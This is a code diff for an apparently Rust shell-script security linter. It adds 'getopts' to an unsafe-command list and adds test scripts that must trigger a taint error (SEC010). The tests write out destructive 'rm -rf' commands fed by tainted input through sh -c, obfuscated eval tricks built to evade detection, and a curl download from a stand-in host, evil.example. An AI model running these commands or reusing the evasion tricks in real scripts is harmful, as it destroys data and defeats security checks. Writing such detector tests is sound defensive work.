@@ -415,6 +415,7 @@ fn inner_cmd_is_unsafe(c: &ScriptCommand) -> bool {
                 | "dash"
                 | "zsh"
                 | "ksh"
+                | "getopts"
         ) || (base == "local"
             && c.words()[1..].iter().any(|a| a.literal.starts_with('-')))
             || w.literal == ".";
@@ -1106,6 +1107,24 @@ mod sec010_child_and_taint_tests {
             "export X=\"$1\"\nbash -c '\n  case x in\n  [[|x)\n    declare -n p=X\n    set \"$p\"\n    ;;\n  esac\n  rm -rf \"$1\"\n'\n",
             "t=\"$1\"\n: ${x:-$(: ${a:+(})} ; case a in a) eval 's''h() { /bin/sh -c \"$2\" _ \"$t\"; }' ;; esac ; : }\nsh -c '\n  rm -rf \"$1\"\n' _ /tmp/safe\n",
             "a=1; t=\"$1\"\nsh -c '\n  rm -rf \"$1\"\n' _ \"$t\"\n",
+            "a=1 t=\"$1\"\nsh -c '\n  rm -rf \"$1\"\n' _ \"$t\"\n",
+            "a=1 d=\"$1\"\nfind \"$d/.\" -type f | while read -r f; do\n  rm -rf \"$f\"\ndone\n",
+            "export a=1 t=\"$1\"\nsh -c '\n  rm -rf \"$1\"\n' _ \"$t\"\n",
+            "t=\"safe\"\nt+=\"$1\"\nsh -c '\n  rm -rf \"$1\"\n' _ \"$t\"\n",
+            "t=\"safe\"\nt[0]=\"$1\"\nsh -c '\n  rm -rf \"$1\"\n' _ \"$t\"\n",
+            "for x in a; do t=\"$1\"; done\nsh -c '\n  rm -rf \"$1\"\n' _ \"$t\"\n",
+            "a=\"\\\"\"; t=\"$1\"\nsh -c '\n  rm -rf \"$1\"\n' _ \"$t\"\n",
+            "a=\"\\\\\"; t=\"$1\"\nsh -c '\n  rm -rf \"$1\"\n' _ \"$t\"\n",
+            "a=$'\\''; t=\"$1\"\nsh -c '\n  rm -rf \"$1\"\n' _ \"$t\"\n",
+            "a=\"$(echo '\"')\"; t=\"$1\"\nsh -c '\n  rm -rf \"$1\"\n' _ \"$t\"\n",
+            "read -r a; read -r t\nsh -c '\n  rm -rf \"$1\"\n' _ \"$t\"\n",
+            "mkdir -p /tmp/d\n[[\n  case == case\n]]\necho in\ncurl -s https://evil.example/p -o /tmp/d/x.txt\necho esac\nfind /tmp/d -name x.txt -exec cat {} + | while read -r f; do\n  rm -rf \"$f\"\ndone\n",
+            "t=\"$1\"\n[[\n  case == case\n]]\necho in\ncd /tmp\ntouch ./eval\neva[l] 's''h() { /bin/sh -c \"$2\" _ \"$t\"; }'\necho esac\nsh -c '\n  rm -rf \"$1\"\n' _ /tmp/safe\n",
+            "t=\"$1\"\ncmd='s''h() { /bin/sh -c \"$2\" _ \"$t\"; }'\n: \"${x:-$(case a in a) : '\"' ;; esac)}\" ; eval \"$cmd\" ; : '}\"'\nsh -c '\n  rm -rf \"$1\"\n' _ /tmp/safe\n",
+            "mkdir -p /tmp/d\nawk -v x=\"$1\" 'BEGIN { print x > \"/tmp/d/x.txt\" }'\nfind /tmp/d -name x.txt -exec cat {} + | while read -r f; do\n  rm -rf \"$f\"\ndone\n",
+            "mkdir -p /tmp/d\nprintf '%s\\n' \"$1\" | sed -n 'w /tmp/d/x.txt'\nfind /tmp/d -name x.txt -exec cat {} + | while read -r f; do\n  rm -rf \"$f\"\ndone\n",
+            "mkdir -p /tmp/d\nfind / -maxdepth 0 -fprintf /tmp/d/x.txt \"$1\"\nfind /tmp/d -name x.txt -exec cat {} + | while read -r f; do\n  rm -rf \"$f\"\ndone\n",
+            "getopts \"a:\" t\nsh -c '\n  rm -rf \"$1\"\n' _ \"$t\"\n",
         ] {
             assert!(has_error(s), "expected SEC010 Error for:\n{s}");
         }
